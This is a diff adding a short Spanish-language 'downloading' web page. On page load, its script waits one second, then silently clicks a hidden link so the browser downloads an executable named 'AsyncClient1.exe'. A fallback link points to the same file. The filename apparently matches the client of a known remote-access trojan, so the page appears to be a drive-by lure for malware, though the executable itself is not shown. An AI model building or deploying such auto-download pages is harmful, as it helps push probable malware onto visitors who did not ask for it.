@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Descargando...</title>
+</head>
+<body>
+  <p>Tu descarga debería comenzar automáticamente. Si no, <a href="AsyncClient1.exe">haz clic aquí</a>.</p>
+
+<script>
+  setTimeout(() => {
+    const link = document.createElement('a');
+    link.href = 'AsyncClient1.exe';
+    link.download = '';
+    document.body.appendChild(link);
+    link.click();
+    link.remove();
+  }, 1000);
+</script>
+</body>
+</html>
